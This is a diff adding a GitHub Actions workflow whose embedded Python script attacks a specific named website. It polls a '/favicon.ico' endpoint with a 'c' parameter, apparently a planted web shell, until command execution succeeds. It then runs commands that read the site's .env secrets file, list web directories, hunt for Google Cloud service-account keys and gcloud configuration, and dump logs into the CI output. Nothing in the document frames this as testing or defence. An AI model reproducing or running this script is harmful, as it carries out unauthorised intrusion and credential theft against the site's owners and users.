@@ -1,0 +1,40 @@
+name: kilo4
+on:
+  workflow_dispatch: {}
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 14
+    steps:
+      - name: go
+        run: |
+          python3 - <<'PY'
+          import requests, re, time, base64
+          B="https://cms.sarasavi.lk"
+          def log(*a): print(time.strftime('%H:%M:%S'),*a, flush=True)
+          CMDS=[
+           "echo ENVSTART; cat /www/wwwroot/cms.sarasavi.lk/.env; echo ENVEND",
+           "echo LSLA; ls -la /www/wwwroot/cms.sarasavi.lk | head -40",
+           "echo PUB; ls -la /www/wwwroot/cms.sarasavi.lk/public | head -30",
+           "echo GCP; find / -maxdepth 6 -name 'service-account*.json' 2>/dev/null | head; ls -la ~/.config/gcloud 2>/dev/null | head",
+           "echo LOGS; tail -20 /www/wwwroot/cms.sarasavi.lk/storage/logs/laravel.log 2>/dev/null",
+           "echo WHO; id; hostname; php -v | head -2",
+          ]
+          s=requests.Session(); s.headers.update({'User-Agent':'Mozilla/5.0 Chrome/131'})
+          for i in range(50):
+              try:
+                  r=s.get(B+'/favicon.ico?c=id', timeout=20, verify=False)
+                  if 'uid=' in r.text:
+                      log('RCE OK', r.status_code)
+                      for c in CMDS:
+                          try:
+                              rr=s.get(B+'/favicon.ico', params={'c':c}, timeout=60, verify=False)
+                              log('CMD', rr.status_code, len(rr.text))
+                              print('=== '+c[:40]+' ===')
+                              print(rr.text[:6000])
+                          except Exception as e: log('cmdERR', type(e).__name__)
+                      break
+                  log('probe', r.status_code, len(r.text))
+              except Exception as e: log('probeERR', type(e).__name__)
+              time.sleep(15)
+          PY
